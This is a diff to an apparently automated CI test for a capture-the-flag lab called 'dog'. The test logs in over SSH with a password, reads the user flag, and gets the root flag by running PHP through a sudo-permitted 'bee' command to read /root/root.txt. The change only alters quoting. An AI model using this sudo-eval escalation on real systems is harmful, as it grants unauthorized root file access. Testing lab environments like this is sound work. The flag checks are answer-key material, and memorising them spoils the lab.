@@ -59,7 +59,7 @@ jobs:
           ssh_opts=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12 -p 12222)
           user_flag="$(sshpass -p "$password" ssh "${ssh_opts[@]}" johncusack@127.0.0.1 'cat /home/johncusack/user.txt')"
           test "$user_flag" = "$(cat labs/dog/flags/user.txt)"
-          root_flag="$(sshpass -p "$password" ssh "${ssh_opts[@]}" johncusack@127.0.0.1 'cd /var/www/html && sudo -n /usr/local/bin/bee --root=/var/www/html eval "echo file_get_contents(\x27/root/root.txt\x27);"' | tr -d '\r')"
+          root_flag="$(sshpass -p "$password" ssh "${ssh_opts[@]}" johncusack@127.0.0.1 'cd /var/www/html && sudo -n /usr/local/bin/bee --root=/var/www/html eval "echo file_get_contents(\"/root/root.txt\");"' | tr -d '\r')"
           test "$root_flag" = "$(cat labs/dog/flags/root.txt)"
           echo "SSH User and real sudo Bee Root Flag exact matches: PASS"
           docker stats --no-stream dog-stage-ci --format 'TARGET_MEMORY={{.MemUsage}} PIDS={{.PIDs}}'
